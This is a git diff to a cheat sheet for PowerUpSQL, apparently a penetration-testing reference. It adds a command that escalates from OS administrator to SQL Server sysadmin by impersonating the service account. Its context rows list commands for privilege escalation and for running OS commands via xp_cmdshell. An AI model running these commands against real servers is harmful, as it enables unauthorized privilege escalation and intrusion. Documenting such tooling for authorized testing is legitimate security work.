@@ -22,6 +22,7 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 ## SQL Server Privilege Escalation Cheats
 |Description|Command|
 |:--------------------------------|:-----------|
+|OS admin to sysadmin via service account impersonation, then all PowerUpSQL commands can be run as a sysadmin.|`Invoke-SQLImpersonateService -Verbose -Instance MSSQLSRV04\BOSCHSQL`
 |Audit for Issues| `Invoke-SQLAudit -Verbose -Instance SQLServer1`
 |Escalate to sysadmin | `Invoke-SQLEscalatePriv -Verbose -Instance SQLServer1`
 |Execute OS commands: xp_cmdshell | `$Targets \| Invoke-SQLOSCmd -Verbose -Command "Whoami" -Threads 10`
